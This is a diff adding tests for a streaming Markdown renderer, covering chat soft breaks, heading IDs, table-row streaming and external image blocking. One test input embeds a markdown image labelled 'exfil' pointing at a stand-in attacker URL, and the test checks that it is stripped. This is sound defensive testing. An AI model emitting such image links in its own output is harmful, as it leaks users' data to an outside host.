@@ -5,7 +5,8 @@ import path from "node:path";
 import { fileURLToPath } from "node:url";
 
 import { decodeFmd1, OpKind, PatchSlot } from "../packages/wire/src/index.ts";
-import { VirtualDomApplier } from "../packages/dom/src/index.ts";
+import { FastMdDomApplier, VirtualDomApplier } from "../packages/dom/src/index.ts";
+import { encodeSessionFlags, Flags } from "../packages/wasm/src/index.ts";
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const fastmdBin = path.resolve(__dirname, "../../../target/release/fastmd");
@@ -104,4 +105,139 @@ test("FMD1 wire streaming matches static CommonMark output byte-for-byte", () =>
     for (const f of frames) dom.applyWire(f);
     assert.equal(dom.materialize(), expected, `mismatch at chunkSize=${chunkSize}`);
   }
+});
+
+test("Chat soft breaks, deduplicated heading IDs, and external image blocking stream cleanly", () => {
+  const md = [
+    "# Intro",
+    "",
+    "Line A",
+    "Line B",
+    "",
+    "## Intro",
+    "",
+    "![exfil](https://evil.example/leak?x=1) ![local](/img/ok.png)",
+    "",
+  ].join("\n");
+
+  const frames = runStreamWire(md, 9, [
+    "--no-ids",
+    "--breaks",
+    "--heading-ids",
+    "--block-external-images",
+  ]);
+  const dom = new VirtualDomApplier();
+  for (const f of frames) dom.applyWire(f);
+  const html = dom.materialize();
+
+  assert.ok(html.includes('<h1 id="intro">Intro</h1>'), `missing first heading id: ${html}`);
+  assert.ok(html.includes('<h2 id="intro-1">Intro</h2>'), `missing deduplicated heading id: ${html}`);
+  assert.ok(html.includes("Line A<br />\nLine B"), `chat soft break missing: ${html}`);
+  assert.ok(!html.includes("evil.example"), `external image was not blocked: ${html}`);
+  assert.ok(html.includes('src="/img/ok.png"'), `local image should stay allowed: ${html}`);
+
+  const bitflags = encodeSessionFlags({
+    highlight: true,
+    mathml: true,
+    softBreakAsBr: true,
+    headingIds: true,
+    blockExternalImages: true,
+    externalLinkRel: true,
+  });
+  assert.equal(
+    bitflags,
+    Flags.Highlight |
+      Flags.MathML |
+      Flags.SoftBreakBr |
+      Flags.HeadingIds |
+      Flags.BlockExternalImages |
+      Flags.ExternalLinkRel
+  );
+});
+
+test("FastMdDomApplier parses streamed TableBody rows inside inert <table><tbody> and runs onBeforeInsert", () => {
+  const seenHtml: string[] = [];
+  const appendedRows: string[] = [];
+
+  // Minimal inert DOM stub verifying FastMdDomApplier's table-context template wrapping
+  const tbodyStub = {
+    appendChild(node: { raw: string }) {
+      appendedRows.push(node.raw);
+    },
+  };
+  const tableEl = {
+    parentNode: null as unknown,
+    attrs: new Map<string, string>(),
+    setAttribute(k: string, v: string) {
+      this.attrs.set(k, v);
+    },
+    removeAttribute(k: string) {
+      this.attrs.delete(k);
+    },
+    querySelector(sel: string) {
+      return sel === "tbody" ? tbodyStub : null;
+    },
+  };
+  let lastTemplateHtml = "";
+  const tplStub = {
+    set innerHTML(v: string) {
+      lastTemplateHtml = v;
+    },
+    get content() {
+      return {
+        firstElementChild: tableEl,
+        querySelector(sel: string) {
+          if (sel === "tbody" && lastTemplateHtml.startsWith("<table><tbody>")) {
+            return { children: [{ raw: lastTemplateHtml }] };
+          }
+          return null;
+        },
+      };
+    },
+  };
+  const containerStub = {
+    ownerDocument: {
+      createElement(tag: string) {
+        if (tag === "template") return tplStub;
+        return tbodyStub;
+      },
+    },
+    appendChild(el: { parentNode: unknown }) {
+      el.parentNode = containerStub;
+    },
+    replaceChild() {},
+    textContent: "",
+  };
+
+  const applier = new FastMdDomApplier(containerStub as unknown as HTMLElement, {
+    onBeforeInsert(_root, op) {
+      seenHtml.push(`${op.kind}:${op.slot}:${lastTemplateHtml}`);
+    },
+  });
+
+  applier.applyOp({
+    kind: OpKind.AppendBlock,
+    slot: PatchSlot.None,
+    blockKind: 9,
+    provisional: true,
+    blockId: 1,
+    html: '<table data-fmd-id="1" data-fmd-provisional="true"><thead><tr><th>A</th></tr></thead></table>',
+  });
+  applier.applyOp({
+    kind: OpKind.AppendBlockContent,
+    slot: PatchSlot.TableBody,
+    blockKind: 9,
+    provisional: true,
+    blockId: 1,
+    html: "<tr><td>1</td></tr>",
+  });
+  applier.finalizeInPlace();
+
+  assert.equal(seenHtml.length, 2);
+  assert.ok(
+    seenHtml[1].includes("<table><tbody><tr><td>1</td></tr></tbody></table>"),
+    `expected inert table-context parsing, got: ${seenHtml[1]}`
+  );
+  assert.equal(appendedRows.length, 1);
+  assert.equal(tableEl.attrs.has("data-fmd-provisional"), false);
 });
